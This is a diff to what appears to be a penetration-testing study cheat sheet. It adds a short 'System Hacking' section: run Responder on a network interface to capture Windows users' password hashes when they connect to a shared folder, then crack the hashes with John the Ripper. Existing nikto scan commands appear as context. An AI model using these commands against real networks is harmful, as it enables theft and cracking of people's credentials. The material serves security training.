@@ -159,6 +159,24 @@ nikto -h https://www.certifiedhacker.com -Cgidirs all
 nikto -h https://www.certifiedhacker.com -o Nikto_Scan_Results -F txt
 ```
 
+# System Hacking
+
+## Linux
+
+- https://www.kali.org/tools/responder/
+- https://github.com/openwall/john
+
+```
+# start responder
+sudo responder -I eth0
+
+# Wait for Windows user to connect by shared folder.
+# Copy hash value into "hash.txt"
+# Run John the Ripper and crack password.
+
+john hash.txt
+```
+
 # Tools with a lot of features and deserved a standalone page
 
 | Name | Child Page |
